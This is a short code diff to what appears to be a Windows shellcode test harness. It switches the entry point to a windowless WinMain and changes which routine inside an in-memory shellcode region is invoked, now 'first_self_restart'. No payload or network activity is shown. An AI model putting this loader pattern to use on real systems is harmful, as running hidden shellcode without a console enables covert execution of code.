@@ -14,7 +14,13 @@
 
 #include <stdio.h>
 #include <Windows.h>
-int main() {
+
+int APIENTRY WinMain(
+	_In_ HINSTANCE hInstance,
+	_In_opt_ HINSTANCE hPrevInstance,
+	_In_ LPSTR    lpCmdLine,
+	_In_ int      nCmdShow
+){
     LoadLibraryA("user32.dll");
     LoadLibraryA("kernel32.dll");
     LoadLibraryA("KernelBase.dll");
@@ -52,10 +58,10 @@ int main() {
     typedef DWORD(*RUNSHELLCODE)(
         );
 
-        reinterpret_cast<RUNSHELLCODE>(reinterpret_cast<char*>(shell_address) +
-            shellcode::rva::fix)();
+        //reinterpret_cast<RUNSHELLCODE>(reinterpret_cast<char*>(shell_address) +
+        //    shellcode::rva::fix)();
     reinterpret_cast<RUNSHELLCODE>(reinterpret_cast<char*>(shell_address) +
-        shellcode::rva::ShellcodeFunctionCallExternExample)();
+        shellcode::rva::first_self_restart)();
 
     //reinterpret_cast<LPTHREAD_START_ROUTINE>(reinterpret_cast<char *>(shell_address) +
     //                                         shellcode::rva::ShellCodeEntryPoint2)((void *)0x9999999);
